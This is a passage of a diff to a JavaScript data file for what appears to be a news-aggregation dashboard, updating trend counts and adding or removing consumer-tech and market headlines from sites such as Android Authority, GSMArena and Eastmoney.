      "resonance": {
@@ -20868,16 +21121,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       79,
        74,
        79,
        79,
        80,
        80,
        80,
+       80,
        80
       ],
-      "observations": 20,
+      "observations": 21,
       "first_seen": 1797421620
      },
      "resonance": {
@@ -20930,10 +21183,10 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       80,
        75,
        80,
        80,
+       81,
        81,
        81,
        81,
@@ -20991,10 +21244,10 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       81,
        76,
        81,
        81,
+       82,
        82,
        82,
        82,
@@ -21052,10 +21305,10 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       82,
        77,
        82,
        82,
+       83,
        83,
        83,
        83,
@@ -21084,6 +21337,276 @@ window.DATA = {
    "accent": "#a855f7",
    "total": 7,
    "items": [
+    {
+     "title": "Gemini’s floating overlay on Android could soon feel more like a proper chat",
+     "url": "https://www.androidauthority.com/gemini-floating-overlay-conversational-chat-window-apk-teardown-3748541",
+     "time": "12-21 13:37",
+     "ts": 1797831461,
+     "summary": "Gemini's overlay could get yet another redesign.",
+     "source": "Android Authority",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "aa81dd313cd4",
+     "keywords_zh": [
+      "消费电子 / 数码"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:aa81dd313cd4",
+     "cluster_size": 1,
+     "sources": [
+      "Android Authority"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Android Authority",
+       "title": "Gemini’s floating overlay on Android could soon feel more like a proper chat",
+       "url": "https://www.androidauthority.com/gemini-floating-overlay-conversational-chat-window-apk-teardown-3748541"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Samsung Galaxy phones could soon get a ‘Hey ChatGPT’ wake word",
+     "url": "https://www.androidauthority.com/open-ai-hey-chatgpt-wake-word-samsung-phones-3748523",
+     "time": "12-21 12:40",
+     "ts": 1797828049,
+     "summary": "Your Galaxy phone could soon answer to yet another name.",
+     "source": "Android Authority",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "a22bfb7bf465",
+     "keywords_zh": [
+      "三星电子"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:a22bfb7bf465",
+     "cluster_size": 1,
+     "sources": [
+      "Android Authority"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Android Authority",
+       "title": "Samsung Galaxy phones could soon get a ‘Hey ChatGPT’ wake word",
+       "url": "https://www.androidauthority.com/open-ai-hey-chatgpt-wake-word-samsung-phones-3748523"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       2
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Samsung might have already started working on the Galaxy S27 FE",
+     "url": "https://www.gsmarena.com/samsung_galaxy_s27_fe_development-news-75995.php",
+     "time": "12-21 12:33",
+     "ts": 1797827582,
+     "summary": "Samsung unveiled the Galaxy S26 FE in August, so we aren't expecting the Galaxy S27 FE anytime soon. But Samsung might already be working on the Galaxy S27 FE. A Samsung device with model designation SM-S751U has appeared in customs records",
+     "source": "GSMArena",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "300140ba2316",
+     "keywords_zh": [
+      "三星电子"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:300140ba2316",
+     "cluster_size": 1,
+     "sources": [
+      "GSMArena"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "GSMArena",
+       "title": "Samsung might have already started working on the Galaxy S27 FE",
+       "url": "https://www.gsmarena.com/samsung_galaxy_s27_fe_development-news-75995.php"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       3
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "一起盘算盘算，2026 到底哪家盘划算？",
+     "url": "https://sspai.com/post/121117",
+     "time": "12-21 11:30",
+     "ts": 1797823800,
+     "summary": "今天花出去的 1 块钱，在谁家买更实在、谁家又能玩出不同的花样？查看全文",
+     "source": "少数派",
+     "agenda_layer": "media",
+     "language": "zh",
+     "id": "db060271d733",
+     "keywords_zh": [
+      "消费电子 / 数码"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:db060271d733",
+     "cluster_size": 1,
+     "sources": [
+      "少数派"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "少数派",
+       "title": "一起盘算盘算，2026 到底哪家盘划算？",
+       "url": "https://sspai.com/post/121117"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       4
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Motorola Razr Flex 27 looks stunning in new hands-on video ahead of CES launch",
+     "url": "https://www.androidauthority.com/motorola-razr-flex-27-hands-on-video-leak-3748510",
+     "time": "12-21 11:29",
+     "ts": 1797823746,
+     "summary": "Here's yet another look at Moto's incoming wide foldable, and this time, it's on video.",
+     "source": "Android Authority",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "4a1af6311aea",
+     "keywords_zh": [
+      "消费电子 / 数码"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:4a1af6311aea",
+     "cluster_size": 1,
+     "sources": [
+      "Android Authority"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Android Authority",
+       "title": "Motorola Razr Flex 27 looks stunning in new hands-on video ahead of CES launch",
+       "url": "https://www.androidauthority.com/motorola-razr-flex-27-hands-on-video-leak-3748510"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       5
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
     {
      "title": "Moto Razr Flex pictured next to iPhone Duo, vivo S70 arrives, Week 51 in review",
      "url": "https://www.gsmarena.com/moto_razr_flex_pictured_next_to_iphone_duo_vivo_s70_arrives_week_51_in_review-news-75985.php",
@@ -21120,13 +21643,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "decay",
       "points": [
        29,
        30,
-       1
+       1,
+       6
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -21177,11 +21701,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       2
+       2,
+       7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21231,11 +21756,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       3
+       3,
+       8
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21285,11 +21811,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       4
+       4,
+       9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21339,11 +21866,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       5
+       5,
+       10
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21393,11 +21921,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       6
+       6,
+       11
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21447,12 +21976,68 @@ window.DATA = {
       }
      ],
      "trajectory": {
+      "label": "decay",
+      "points": [
+       7,
+       12
+      ],
+      "observations": 2,
+      "first_seen": 1797820161
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Hands-on: Belkin’s leather iPhone Duo MagSafe wallet has a kickstand, fits 4 cards",
+     "url": "https://9to5mac.com/2026/12/20/belkin-magsafe-wallet-made-for-iphone-duo-hands-on",
+     "time": "12-21 07:40",
+     "ts": 1797810000,
+     "summary": "iPhone Duo, because of its shorter form factor, doesn’t work with most MagSafe accessories on the market. Belkin, along with many other accessory makers, have started producing accessories made for the iPhone Duo, and today we’ll be looking",
+     "source": "9to5Mac",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "ba1ad5c2b54f",
+     "keywords_zh": [
+      "苹果",
+      "消费电子"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:ba1ad5c2b54f",
+     "cluster_size": 1,
+     "sources": [
+      "9to5Mac"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "9to5Mac",
+       "title": "Hands-on: Belkin’s leather iPhone Duo MagSafe wallet has a kickstand, fits 4 cards",
+       "url": "https://9to5mac.com/2026/12/20/belkin-magsafe-wallet-made-for-iphone-duo-hands-on"
+      }
+     ],
+     "trajectory": {
       "label": "new",
       "points": [
-       7
+       13
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -21501,11 +22086,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       8
+       8,
+       14
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21556,11 +22142,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       9
+       9,
+       15
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21612,11 +22199,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       10
+       10,
+       16
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21668,11 +22256,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       11
+       11,
+       17
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21722,11 +22311,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       12
+       12,
+       18
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21777,11 +22367,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       13
+       13,
+       19
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21831,11 +22422,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       14
+       14,
+       20
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21886,11 +22478,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       15
+       15,
+       21
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21940,11 +22533,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       16
+       16,
+       22
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -21995,11 +22589,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       17
+       17,
+       23
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -22050,11 +22645,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       18
+       18,
+       24
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -22104,11 +22700,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       19
+       19,
+       25
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -22158,11 +22755,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       20
+       20,
+       26
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -22212,11 +22810,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       21
+       21,
+       27
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -22266,11 +22865,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       22
+       22,
+       28
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -22323,9 +22923,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        3,
-       23
+       23,
+       29
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -22378,9 +22979,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        4,
-       24
+       24,
+       30
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -22434,9 +23036,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        5,
-       25
+       25,
+       31
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -22489,9 +23092,10 @@ window.DATA = {
       "label": "decay",
       "points": [
        6,
-       26
+       26,
+       32
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -22504,121 +23108,6 @@ window.DATA = {
        "media"
       ],
       "time_windows": 2
-     }
-    },
-    {
-     "title": "Weekly poll results: the Xiaomi 18 might prove more popular than its Pro sibling",
-     "url": "https://www.gsmarena.com/weekly_poll_results_the_xiaomi_18_might_prove_more_popular_than_its_pro_sibling-news-75952.php",
-     "time": "12-20 17:01",
-     "ts": 1797757262,
-     "summary": "While the Xiaomi 18 Pro Max won the first poll over the smaller Pro, the Xiaomi 18 Pro won the second poll. The high pricing for Europe played a major role. That was just between those two, however. Now we may have another plot twist on our",
-     "source": "GSMArena",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "abc55dad527a",
-     "keywords_zh": [
-      "消费电子 / 数码"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:abc55dad527a",
-     "cluster_size": 1,
-     "sources": [
-      "GSMArena"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "GSMArena",
-       "title": "Weekly poll results: the Xiaomi 18 might prove more popular than its Pro sibling",
-       "url": "https://www.gsmarena.com/weekly_poll_results_the_xiaomi_18_might_prove_more_popular_than_its_pro_sibling-news-75952.php"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       1,
-       7,
-       27
-      ],
-      "observations": 3,
-      "first_seen": 1797759993
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 3
-     }
-    },
-    {
-     "title": "Apple says its Siri team is building the ‘next generation of agents’",
-     "url": "https://9to5mac.com/2026/12/19/apple-siri-ai-agents-on-device",
-     "time": "12-20 06:11",
-     "ts": 1797718261,
-     "summary": "Apple’s Siri team is apparently building AI agents designed to run on devices like the iPhone. In a new job listing, Apple says it is “building the next generation of agents and deploying them at the largest customer scale in the world.” mo",
-     "source": "9to5Mac",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "e53183403908",
-     "keywords_zh": [
-      "苹果",
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:e53183403908",
-     "cluster_size": 1,
-     "sources": [
-      "9to5Mac"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "9to5Mac",
-       "title": "Apple says its Siri team is building the ‘next generation of agents’",
-       "url": "https://9to5mac.com/2026/12/19/apple-siri-ai-agents-on-device"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       9,
-       9,
-       11,
-       15,
-       28
-      ],
-      "observations": 5,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 4
      }
     },
     {
@@ -22662,9 +23151,10 @@ window.DATA = {
        17,
        19,
        22,
-       29
+       29,
+       33
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -22721,9 +23211,10 @@ window.DATA = {
        19,
        20,
        23,
-       30
+       30,
+       34
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -22779,9 +23270,10 @@ window.DATA = {
        20,
        21,
        24,
-       31
+       31,
+       35
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -22838,68 +23330,10 @@ window.DATA = {
        21,
        22,
        25,
-       32
+       32,
+       36
       ],
-      "observations": 6,
-      "first_seen": 1797686402
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 5
-     }
-    },
-    {
-     "title": "The best Android calendar app isn’t on the Play Store. Here’s how to install it",
-     "url": "https://www.androidauthority.com/best-android-calendar-app-not-on-play-store-3745874",
-     "time": "12-19 18:00",
-     "ts": 1797674406,
-     "summary": "I tried over a dozen calendar apps before settling on MA Calendar. Here’s why I think it’s worth installing.",
-     "source": "Android Authority",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "5a9a0e270466",
-     "keywords_zh": [
-      "消费电子 / 数码"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:5a9a0e270466",
-     "cluster_size": 1,
-     "sources": [
-      "Android Authority"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Android Authority",
-       "title": "The best Android calendar app isn’t on the Play Store. Here’s how to install it",
-       "url": "https://www.androidauthority.com/best-android-calendar-app-not-on-play-store-3745874"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       6,
-       23,
-       23,
-       23,
-       26,
-       33
-      ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -22957,9 +23391,10 @@ window.DATA = {
        24,
        24,
        27,
-       34
+       34,
+       37
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -23017,9 +23452,10 @@ window.DATA = {
        25,
        25,
        28,
-       35
+       35,
+       38
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -23071,16 +23507,16 @@ window.DATA = {
      "trajectory": {
       "label": "decay",
       "points": [
-       6,
        9,
        15,
        26,
        26,
        26,
        29,
-       36
+       36,
+       39
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -23132,138 +23568,16 @@ window.DATA = {
      "trajectory": {
       "label": "decay",
       "points": [
-       8,
        11,
        17,
        27,
        27,
        27,
        30,
-       37
+       37,
+       40
       ],
-      "observations": 9,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 7
-     }
-    },
-    {
-     "title": "OnePlus 16R may be how the rest of the world meets China’s OnePlus Turbo 7 Pro",
-     "url": "https://www.androidauthority.com/oneplus-16r-specs-firmware-leak-3748480",
-     "time": "12-19 06:17",
-     "ts": 1797632262,
-     "summary": "The rest of the world, minus North America and Europe, of course.",
-     "source": "Android Authority",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "bdf29bf69453",
-     "keywords_zh": [
-      "消费电子 / 数码"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:bdf29bf69453",
-     "cluster_size": 1,
-     "sources": [
-      "Android Authority"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Android Authority",
-       "title": "OnePlus 16R may be how the rest of the world meets China’s OnePlus Turbo 7 Pro",
-       "url": "https://www.androidauthority.com/oneplus-16r-specs-firmware-leak-3748480"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       15,
-       18,
-       23,
-       29,
-       29,
-       29,
-       32,
-       38
-      ],
-      "observations": 9,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 7
-     }
-    },
-    {
-     "title": "Samsung prepares fresh Galaxy Store warnings for apps from unverified developers",
-     "url": "https://www.androidauthority.com/samsung-galaxy-store-unverified-developer-messages-3748487",
-     "time": "12-19 06:07",
-     "ts": 1797631637,
-     "summary": "The new messages distinguish between blocked downloads and updates.",
-     "source": "Android Authority",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "098207f11dd4",
-     "keywords_zh": [
-      "三星电子"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:098207f11dd4",
-     "cluster_size": 1,
-     "sources": [
-      "Android Authority"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Android Authority",
-       "title": "Samsung prepares fresh Galaxy Store warnings for apps from unverified developers",
-       "url": "https://www.androidauthority.com/samsung-galaxy-store-unverified-developer-messages-3748487"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       16,
-       19,
-       24,
-       30,
-       30,
-       30,
-       33,
-       39
-      ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -23315,16 +23629,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       36,
        38,
        39,
        40,
        40,
        40,
        40,
-       40
+       40,
+       41
       ],
-      "observations": 20,
+      "observations": 21,
       "first_seen": 1796400092
      },
      "resonance": {
@@ -23338,67 +23652,6 @@ window.DATA = {
       ],
       "time_windows": 16
      }
-    },
-    {
-     "title": "具透 Plus：近期你可能感兴趣的小众硬件和外设",
-     "url": "https://sspai.com/prime/story/inside-release-notes-261218",
-     "time": "12-18 16:08",
-     "ts": 1797581314,
-     "summary": "iPhone13mini，现（拟）以Android提供考验小屏手机党诚意的时刻（又）到了。2022年，因为找不到合适的屏幕供应商，Pebble创始人EricMigicovsky提出的SmallAndr ...查看全文本文为会员文章，出自《单篇文章》，订阅后可阅读全文。",
-     "source": "少数派",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "211e5fe6b2e5",
-     "keywords_zh": [
-      "消费电子 / 数码"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:211e5fe6b2e5",
-     "cluster_size": 1,
-     "sources": [
-      "少数派"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "少数派",
-       "title": "具透 Plus：近期你可能感兴趣的小众硬件和外设",
-       "url": "https://sspai.com/prime/story/inside-release-notes-261218"
-      }
-     ],
-     "trajectory": {
-      "label": "steady",
-      "points": [
-       37,
-       39,
-       40,
-       41,
-       41,
-       41,
-       41,
-       41
-      ],
-      "observations": 11,
-      "first_seen": 1797588349
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 9
-     }
     }
    ]
   },
@@ -23409,10 +23662,1295 @@ window.DATA = {
    "total": 13,
    "items": [
     {
+     "title": "Omdia：预计明年DRAM平均售价将上涨40.9%",
+     "url": "https://finance.eastmoney.com/news/1355,202612213960137174.html",
+     "time": "12-21 13:42",
+     "ts": 1797831728,
+     "summary": "研究公司Omdia在12月20日发布的最新DRAM市场报告中预测，明年DRAM平均售价将上涨40.9%，从今年的每Gb（吉比特）1.67美元升至2.36美元。这一涨幅较其9月报告预测的31.5%高出9.4个百分点。根据该机构的预测，DRAM售价预计将在明年达到峰值，随后于2028年回落至2.21美元，2029年进一步回落至1.68美元，2030年降至1.44美元。（文章来源：财联社）",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "9c387face79a",
+     "keywords_zh": [
+      "DRAM",
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [
+      "国投白银LOF",
+      "黄金ETF华安"
+     ],
+     "relevance_score": 7,
+     "topic_id": "topic:9b040ddc202a",
+     "cluster_size": 2,
+     "sources": [
+      "东方财富股票",
+      "东方财富资讯"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "Omdia：预计明年DRAM平均售价将上涨40.9%",
+       "url": "https://finance.eastmoney.com/news/1355,202612213960137174.html"
+      },
+      {
+       "source": "东方财富资讯",
+       "title": "机构上调明年DRAM价格预期 料市场规模破万亿美元",
+       "url": "https://finance.eastmoney.com/news/1354,202612213960125753.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 2,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "微软CEO警告称AI正在降低网络攻击门槛，呼吁降低网络防御成本",
+     "url": "https://stock.eastmoney.com/news/1611,202612213960136188.html",
+     "time": "12-21 13:40",
+     "ts": 1797831658,
+     "summary": "微软(MSFT.O)首席执行官萨提亚·纳德拉警告称，人工智能技术的进步正在使网络攻击变得更加快速、容易实施。他呼吁整个行业让网络安全防御人员更早、更低成本地获得先进AI工具，以应对日益增长的安全威胁。纳德拉表示，AI模型正在越来越多地识别计算机系统中的安全漏洞，使攻击者能够在漏洞得到修复之前，更快地加以利用。他表示，“网络攻击的门槛已经降低。现在，任何人只需向一个AI智能体发送一条简单指令，就可能启动一个持续实施攻击的攻击者，其能力过去只有民族国家级别的组织才能具备。这给整个",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "3815f7b7b54d",
+     "keywords_zh": [
+      "微软",
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:3815f7b7b54d",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "微软CEO警告称AI正在降低网络攻击门槛，呼吁降低网络防御成本",
+       "url": "https://stock.eastmoney.com/news/1611,202612213960136188.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       2
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "AI重构网络攻防平衡：安全投入抗周期性凸显 2027年迎订单收入检验期",
+     "url": "https://finance.eastmoney.com/news/11134,202612213960136831.html",
+     "time": "12-21 13:40",
